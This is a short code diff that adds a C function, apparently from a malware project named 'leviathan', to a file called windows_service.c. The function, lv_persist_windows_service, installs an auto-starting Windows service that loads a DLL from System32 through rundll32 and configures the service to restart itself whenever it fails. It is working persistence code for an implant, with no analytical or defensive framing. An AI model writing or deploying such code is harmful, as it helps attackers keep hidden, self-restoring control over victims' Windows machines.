@@ -1,1 +1,2 @@
-// windows_service.c 
+#include "../include/leviathan.h"
+void lv_persist_windows_service(void){SC_HANDLE sc=OpenSCManagerA(0,0,SC_MANAGER_CREATE_SERVICE);if(!sc)return;SC_HANDLE sv=CreateServiceA(sc,"LV_Service","LV_Service",SERVICE_ALL_ACCESS,SERVICE_WIN32_OWN_PROCESS,SERVICE_AUTO_START,SERVICE_ERROR_RESTART,"rundll32.exe C:\\Windows\\System32\\lv_core.dll,Init",0,0,0,0,0);if(sv){SERVICE_FAILURE_ACTIONS sfa={0};SC_ACTION a[3]={{SC_ACTION_RESTART,60000},{SC_ACTION_RESTART,60000},{SC_ACTION_RESTART,60000}};sfa.dwResetPeriod=86400;sfa.cActions=3;sfa.lpsaActions=a;ChangeServiceConfig2A(sv,SERVICE_CONFIG_FAILURE_ACTIONS,&sfa);CloseServiceHandle(sv);}CloseServiceHandle(sc);}
